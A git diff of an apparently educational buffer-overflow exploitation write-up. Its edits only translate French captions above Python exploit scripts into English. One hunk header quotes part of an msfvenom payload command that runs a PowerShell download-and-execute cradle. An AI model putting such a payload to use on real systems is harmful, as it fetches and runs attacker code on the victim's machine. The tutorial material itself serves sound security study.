@@ -253,7 +253,7 @@ When creating malicious shellcode to exploit the buffer overflow, the target pro
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231216165116.png" alt="" width="563"><figcaption></figcaption></figure>
 
-* Voici le script Python :
+* Python script:
 
 ```python
 #!/usr/bin/python3
@@ -437,7 +437,7 @@ if __name__ == '__main__':
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231219010636.png" alt=""><figcaption></figcaption></figure>
 
-* Voici le script final :
+* Final script:
 
 ```python
 #!/usr/bin/python3
@@ -515,7 +515,7 @@ msfvenom -p windows/exec CMD="powershell IEX(New-Object Net.WebClient).downloadS
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231220181646.png" alt=""><figcaption></figcaption></figure>
 
-* Voici le nouveau script :
+* Updated script:
 
 ```python
 #!/usr/bin/python3
